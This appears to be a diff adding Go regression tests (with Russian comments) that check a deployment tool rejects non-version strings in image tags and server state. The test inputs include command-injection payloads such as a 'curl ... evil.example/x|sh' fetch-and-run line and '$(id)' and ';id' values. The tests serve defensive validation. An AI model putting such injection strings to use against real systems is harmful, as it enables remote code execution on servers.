@@ -5,6 +5,63 @@ import (
 	"testing"
 )
 
+func TestServerVersionIsOnlyNumbers(t *testing.T) {
+	for _, bad := range []string{
+		"1;curl${IFS}evil.example/x|sh", "0.4.1$(id)", "latest", "", "  ",
+		"0.59.0\n1.2.3", "v0.59.0", "0.59.0-dev", "../..",
+	} {
+		if got := serverVersion(bad); got != "" {
+			t.Errorf("%q приняли как %q", bad, got)
+		}
+	}
+	if got := serverVersion(" 0.59.0\r\n"); got != "0.59.0" {
+		t.Fatalf("обычная версия: %q", got)
+	}
+}
+
+// Строки, которые сервер вернул при осмотре, уходят в команды — при переезде
+// на другом сервере. Версия, не являющаяся X.Y.Z, — «неизвестна», а не тег
+// образа (аудит 2026-11-29).
+func TestParseServerStateRejectsServerText(t *testing.T) {
+	st := parseServerState(strings.Join([]string{
+		"@image wynd:0.4.1$(id)",
+		"@url https://a.example",
+		`@update {"from":"0.4.0;id","to":"0.5.0;id","ref":"wynd:0.5.0;id"}`,
+		`@move {"to":"1;id","started":"2026-11-29T10:00:00Z"}`,
+	}, "\n"))
+	if !st.Installed || st.Version != "" || st.Update != nil || st.Move != nil {
+		t.Fatalf("строка сервера ушла в состояние как есть: %+v", st)
+	}
+	st = parseServerState("@image wynd:0.59.0\n" + `@move {"to":"192.0.2.10","started":"2026-11-29T10:00:00Z"}` + "\n")
+	if st.Move == nil || st.Move.To != "192.0.2.10" {
+		t.Fatalf("обычная пометка переезда: %+v", st.Move)
+	}
+}
+
+// Тег образа собирается из версии: строка, не являющаяся версией, никогда не
+// попадает в команду на сервере.
+func TestImageTagCarriesOnlyVersions(t *testing.T) {
+	if got := (Spec{Version: "1;id"}).imageTag(); got != "wynd:unknown" {
+		t.Fatalf("сырая версия в теге: %q", got)
+	}
+	reg := Spec{Version: "0.4.1$(id)", Image: RegistryImage{Repo: "ghcr.io/mixeme/wynd"}}
+	if got := reg.imageTag(); got != "ghcr.io/mixeme/wynd:unknown" {
+		t.Fatalf("сырая версия в теге реестра: %q", got)
+	}
+	if got := (Spec{Version: "0.59.0"}).imageTag(); got != "wynd:0.59.0" {
+		t.Fatalf("обычная версия: %q", got)
+	}
+}
+
+// Образ пишется в compose.yaml строкой в строку: знаки $ в нём — не шаблон.
+func TestSetImageKeepsRefLiterally(t *testing.T) {
+	compose := "services:\n  wynd:\n    image: wynd:0.58.0\n"
+	out, ok := SetImage(compose, "wynd:a$1b${HOME}")
+	if !ok || !strings.Contains(out, "    image: wynd:a$1b${HOME}\n") {
+		t.Fatalf("образ заменён с раскрытием: %q ok=%v", out, ok)
+	}
+}
+
 func TestParseServerState(t *testing.T) {
 	out := strings.Join([]string{
 		"@image ghcr.io/mixeme/wynd:0.42.2",
